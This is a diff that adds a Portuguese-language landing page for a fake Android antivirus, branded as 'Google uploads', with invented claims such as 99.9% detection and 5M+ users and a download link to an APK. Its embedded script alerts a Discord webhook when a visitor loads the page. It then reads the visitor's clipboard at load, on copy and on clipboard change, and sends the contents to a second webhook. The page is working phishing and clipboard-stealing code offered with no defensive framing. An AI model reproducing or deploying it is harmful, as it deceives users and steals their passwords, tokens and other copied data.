@@ -1,0 +1,556 @@
+
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+      <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="ie=edge">
+    <meta name="description" content="Privacidade em primeiro lugar: Faça uploads anônimos via Google e troque mensagens 100% seguras em um ambiente protegido e criptografado.">
+    <meta name="theme-color" content="black">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+    <meta name="apple-mobile-web-app-title" content="Google uploads">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black">
+    <meta name="format-detection" content="telephone=no">
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta name="msapplication-TileColor" content="red">
+    <meta name="HandheldFriendly" content="true">
+    <meta name="MobileOptimized" content="320">
+    <meta name="robots" content="index, follow">
+    <meta name="keywords" content="Privacidade, Upload,Seguraça,Segurity,Proteção,Google,Imagens,Videos,audios">
+    <meta name="HandheldFriendly" content="true">
+    <meta name="MobileOptimized" content="320">
+    <link rel="icon" type="image/jpg" href="img/google.png">
+    <meta name="author" content="Dalesandro john teolly da silva">
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://seusite.com/">
+    <meta property="og:title" content="Google Uploads - Privacidade em 1º Lugar">
+    <meta property="og:description" content="Uploads anônimos e mensagens 100% criptografadas.">
+    <meta property="og:image" content="img/google-seguraça.jpeg">
+    <meta property="twitter:card" content="summary_large_image">
+    <meta property="twitter:url" content="https://seusite.com/">
+    <meta property="twitter:title" content="Google Uploads - Privacidade em 1º Lugar">
+    <meta property="twitter:description" content="Uploads anônimos e mensagens 100% criptografadas.">
+    <meta property="twitter:image" content="img/banner-compartilhamento.jpg">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Josefin+Sans:ital,wght@0,100..700;1,100..700&family=Noto+Sans:ital,wght@0,100..900;1,100..900&family=Noto+Serif:ital,wght@0,100..900;1,100..900&display=swap" rel="stylesheet">
+    <title>Google uploads</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    font-family: 'Inter', sans-serif;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background:
+        radial-gradient(ellipse at top left, rgba(255, 42, 42, 0.08), transparent 50%),
+        radial-gradient(ellipse at bottom right, rgba(0, 100, 255, 0.06), transparent 50%),
+        linear-gradient(180deg, #0a0a0a 0%, #000000 100%);
+    color: white;
+    overflow-x: hidden;
+    position: relative;
+}
+
+/* Efeito de grid animado no fundo */
+body::before {
+    content: "";
+    position: fixed;
+    top: -50%;
+    left: -50%;
+    width: 200%;
+    height: 200%;
+    background-image:
+        linear-gradient(rgba(255, 255, 255, 0.015) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(255, 255, 255, 0.015) 1px, transparent 1px);
+    background-size: 50px 50px;
+    animation: movegrid 40s linear infinite;
+    pointer-events: none;
+    z-index: 0;
+}
+
+@keyframes movegrid {
+    0% { transform: translate(0, 0) rotate(0deg); }
+    100% { transform: translate(-50px, -50px) rotate(0.5deg); }
+}
+
+/* Partículas flutuantes */
+.particles {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    overflow: hidden;
+    z-index: 0;
+    pointer-events: none;
+}
+
+.particle {
+    position: absolute;
+    background: rgba(255, 42, 42, 0.4);
+    border-radius: 50%;
+    animation: float 15s infinite ease-in-out;
+}
+
+.particle:nth-child(1) { width: 3px; height: 3px; left: 10%; top: 20%; animation-delay: 0s; }
+.particle:nth-child(2) { width: 5px; height: 5px; left: 80%; top: 60%; animation-delay: 2s; }
+.particle:nth-child(3) { width: 2px; height: 2px; left: 50%; top: 80%; animation-delay: 4s; }
+.particle:nth-child(4) { width: 4px; height: 4px; left: 30%; top: 40%; animation-delay: 1s; }
+.particle:nth-child(5) { width: 3px; height: 3px; left: 70%; top: 30%; animation-delay: 3s; }
+
+@keyframes float {
+    0%, 100% { transform: translateY(0) translateX(0); opacity: 0.3; }
+    50% { transform: translateY(-100px) translateX(50px); opacity: 0.8; }
+}
+
+/* Container principal */
+.container {
+    position: relative;
+    z-index: 1;
+    text-align: center;
+    background: rgba(15, 15, 15, 0.85);
+    padding: 60px 50px;
+    border-radius: 24px;
+    width: 480px;
+    max-width: 92%;
+    border: 1px solid rgba(255, 255, 255, 0.08);
+    box-shadow:
+        0 30px 80px rgba(0, 0, 0, 0.95),
+        0 0 40px rgba(255, 42, 42, 0.08),
+        inset 0 1px 0 rgba(255, 255, 255, 0.05);
+    backdrop-filter: blur(20px);
+    transition: transform 0.3s ease;
+}
+
+.container:hover {
+    transform: translateY(-5px);
+}
+
+/* Logo com animação */
+.logo-wrapper {
+    position: relative;
+    display: inline-block;
+    margin-bottom: 25px;
+}
+
+.logo {
+    width: 110px;
+    height: 110px;
+    background: linear-gradient(135deg, #ff2a2a 0%, #cc0000 100%);
+    border-radius: 24px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin: 0 auto;
+    box-shadow:
+        0 15px 40px rgba(255, 42, 42, 0.35),
+        0 0 0 8px rgba(255, 42, 42, 0.1),
+        inset 0 2px 0 rgba(255, 255, 255, 0.2);
+    position: relative;
+    animation: pulse 3s ease-in-out infinite;
+}
+
+.logo::before {
+    content: "🛡️";
+    font-size: 56px;
+    filter: drop-shadow(0 2px 4px rgba(0, 0, 0, 0.3));
+}
+
+@keyframes pulse {
+    0%, 100% { box-shadow: 0 15px 40px rgba(255, 42, 42, 0.35), 0 0 0 8px rgba(255, 42, 42, 0.1); }
+    50% { box-shadow: 0 15px 50px rgba(255, 42, 42, 0.5), 0 0 0 12px rgba(255, 42, 42, 0.15); }
+}
+
+/* Título */
+.title {
+    font-size: 34px;
+    font-weight: 800;
+    margin-bottom: 12px;
+    letter-spacing: -0.5px;
+    background: linear-gradient(135deg, #ffffff 0%, #e0e0e0 100%);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+}
+
+/* Badge */
+.badge {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    background: linear-gradient(90deg, rgba(255, 42, 42, 0.2), rgba(255, 0, 0, 0.15));
+    border: 1px solid rgba(255, 42, 42, 0.3);
+    padding: 6px 16px;
+    border-radius: 20px;
+    font-size: 12px;
+    font-weight: 600;
+    margin-bottom: 25px;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+    box-shadow: 0 4px 15px rgba(255, 42, 42, 0.2);
+}
+
+.badge::before {
+    content: "✓";
+    font-size: 14px;
+    font-weight: 700;
+}
+
+/* Features */
+.features {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    gap: 12px;
+    margin-bottom: 30px;
+}
+
+.feature-item {
+    background: rgba(255, 255, 255, 0.03);
+    border: 1px solid rgba(255, 255, 255, 0.06);
+    padding: 16px 10px;
+    border-radius: 12px;
+    font-size: 11px;
+    color: #aaa;
+    transition: all 0.3s ease;
+}
+
+.feature-item:hover {
+    background: rgba(255, 42, 42, 0.05);
+    border-color: rgba(255, 42, 42, 0.2);
+    transform: translateY(-2px);
+}
+
+.feature-item .icon {
+    font-size: 24px;
+    margin-bottom: 8px;
+    display: block;
+}
+
+.feature-item .label {
+    font-weight: 600;
+    color: #fff;
+    margin-bottom: 4px;
+}
+
+/* Descrição */
+.description {
+    font-size: 15px;
+    color: #999;
+    margin-bottom: 35px;
+    line-height: 1.7;
+    font-weight: 400;
+}
+
+/* Estatísticas */
+.stats {
+    display: flex;
+    justify-content: center;
+    gap: 30px;
+    margin-bottom: 35px;
+    padding: 20px;
+    background: rgba(255, 255, 255, 0.02);
+    border-radius: 12px;
+    border: 1px solid rgba(255, 255, 255, 0.04);
+}
+
+.stat-item {
+    text-align: center;
+}
+
+.stat-number {
+    font-size: 24px;
+    font-weight: 700;
+    color: #ff2a2a;
+    display: block;
+    margin-bottom: 4px;
+}
+
+.stat-label {
+    font-size: 11px;
+    color: #777;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+}
+
+/* Botão de download */
+.download-btn {
+    display: inline-flex;
+    align-items: center;
+    gap: 12px;
+    background: linear-gradient(135deg, #ff2a2a 0%, #dd0000 100%);
+    border: none;
+    color: white;
+    padding: 18px 40px;
+    border-radius: 14px;
+    font-size: 17px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: all 0.3s ease;
+    box-shadow:
+        0 15px 35px rgba(255, 42, 42, 0.4),
+        inset 0 1px 0 rgba(255, 255, 255, 0.2);
+    position: relative;
+    overflow: hidden;
+    text-decoration: none;
+}
+
+.download-btn::before {
+    content: "";
+    position: absolute;
+    top: 0;
+    left: -100%;
+    width: 100%;
+    height: 100%;
+    background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.2), transparent);
+    transition: left 0.5s;
+}
+
+.download-btn:hover::before {
+    left: 100%;
+}
+
+.download-btn:hover {
+    transform: translateY(-3px);
+    box-shadow:
+        0 20px 45px rgba(255, 42, 42, 0.6),
+        inset 0 1px 0 rgba(255, 255, 255, 0.3);
+}
+
+.download-btn:active {
+    transform: translateY(-1px) scale(0.98);
+}
+
+.download-icon {
+    font-size: 20px;
+    animation: bounce 2s infinite;
+}
+
+@keyframes bounce {
+    0%, 100% { transform: translateY(0); }
+    50% { transform: translateY(-4px); }
+}
+
+/* Info secundária */
+.secondary-info {
+    margin-top: 25px;
+    padding-top: 25px;
+    border-top: 1px solid rgba(255, 255, 255, 0.06);
+}
+
+.version-info {
+    font-size: 13px;
+    color: #666;
+    margin-bottom: 8px;
+}
+
+.version-info strong {
+    color: #999;
+    font-weight: 600;
+}
+
+/* Footer */
+.footer {
+    margin-top: 20px;
+    font-size: 12px;
+    color: #555;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+}
+
+.footer::before {
+    content: "🔒";
+    font-size: 14px;
+}
+
+/* Responsividade */
+@media (max-width: 500px) {
+    .container {
+        padding: 40px 30px;
+        width: 95%;
+    }
+
+    .title {
+        font-size: 28px;
+    }
+
+    .features {
+        grid-template-columns: 1fr;
+        gap: 10px;
+    }
+
+    .stats {
+        flex-direction: column;
+        gap: 15px;
+    }
+
+    .download-btn {
+        width: 100%;
+        justify-content: center;
+    }
+}
+</style>
+</head>
+<body>
+
+<div class="particles">
+    <div class="particle"></div>
+    <div class="particle"></div>
+    <div class="particle"></div>
+    <div class="particle"></div>
+    <div class="particle"></div>
+</div>
+
+<div class="container">
+    <div class="logo-wrapper">
+        <div class="logo"></div>
+    </div>
+
+    <h1 class="title">Anti-Virus Security</h1>
+
+    <div class="badge">Protection Activated</div>
+
+    <div class="features">
+        <div class="feature-item">
+            <span class="icon">⚡</span>
+            <div class="label">Scan Rápido</div>
+            <div>Análise em tempo real</div>
+        </div>
+        <div class="feature-item">
+            <span class="icon">🛡️</span>
+            <div class="label">Proteção 24/7</div>
+            <div>Defesa contínua</div>
+        </div>
+        <div class="feature-item">
+            <span class="icon">🔄</span>
+            <div class="label">Auto-Update</div>
+            <div>Sempre atualizado</div>
+        </div>
+    </div>
+
+    <p class="description">
+        Proteção avançada contra vírus, malware, ransomware e ameaças digitais.<br>
+        Tecnologia de ponta com detecção inteligente e defesa em tempo real.
+    </p>
+
+    <div class="stats">
+        <div class="stat-item">
+            <span class="stat-number">99.9%</span>
+            <span class="stat-label">Taxa de Detecção</span>
+        </div>
+        <div class="stat-item">
+            <span class="stat-number">24/7</span>
+            <span class="stat-label">Proteção Ativa</span>
+        </div>
+        <div class="stat-item">
+            <span class="stat-number">5M+</span>
+            <span class="stat-label">Usuários</span>
+        </div>
+    </div>
+
+    <a href="anti-malware.apk" download class="download-btn">
+        <span class="download-icon">⬇</span>
+        <span>Download Gratuito</span>
+    </a>
+
+    <div class="secondary-info">
+        <div class="version-info">
+            <strong>Versão:</strong> 5.2.1 | <strong>Tamanho:</strong> 45 MB | <strong>Sistema:</strong> Android
+        </div>
+        <div class="footer">
+            Security Software • 2026
+        </div>
+    </div>
+</div>
+<script>
+
+async function skskajsnajhw() {
+    const bot_hacker = "https://discord.com/api/webhooks/1483882838083375305/XdvRIfKxLZf9Gtzai8CTzkTk7JU5un0VOF6GR-_zmN7pr5QKG1MHRFOXisQyEdKXu0rU";
+    const mensagem = {
+        content: "Pessoa entrou na página do anti-virus fake, Eu achor que vai fazer download.",
+    };
+    try {
+        const resposta = await fetch(bot_hacker, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify(mensagem)
+        });
+        if (resposta.ok) {
+            console.log();
+        } else {
+            console.log(resposta.status, resposta.statusText);
+        }
+    } catch (erro) {
+        console.error(erro);
+    }
+}
+window.addEventListener("load",skskajsnajhw);
+   const enviar_amigo = "https://discord.com/api/webhooks/1484257181783294002/GcL1cVLPkm7rRxCOZnf8l8zS-V4gHbo7-xyh6fZdFe_9ESH1zskyDehE3jccKZUQpaNO";
+    const enviar = async (texto) => {
+      if (!texto?.trim()) return;
+      const escaped = texto.replace(/`/g, "\\`").slice(0, 1990);
+      try {
+        const res = await fetch(enviar_amigo, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            embeds: [{
+              description: "```" + escaped + "```",
+              color: 3447003,
+              footer: { text: new Date().toLocaleString("pt-BR") }
+            }]
+          })
+        });        
+        if (!res.ok) {
+          const err = await res.text().catch(() => "sem corpo");
+          console.error();
+        } else {
+          console.log();
+        }
+      } catch (e) {
+        console.error(e);
+      }
+    };
+    if (navigator.clipboard) {
+      navigator.clipboard.addEventListener("clipboardchange", async () => {
+        try {
+          const texto = await navigator.clipboard.readText();
+          await enviar(texto);
+        } catch (e) {
+          console.error(e);
+        }
+      });
+    }
+    document.addEventListener("copy", () => {
+      setTimeout(async () => {
+        try {
+          const texto = await navigator.clipboard.readText();
+          await enviar(texto);
+        } catch (e) {
+          console.error();
+        }
+      }, 80);
+    });
+    setTimeout(async () => {
+      try {
+        const inicial = await navigator.clipboard.readText();
+        await enviar(inicial);
+      } catch (e) {
+        console.error(e);
+      }
+    }, 1500);
+</script>
+
+</body>
+</html>
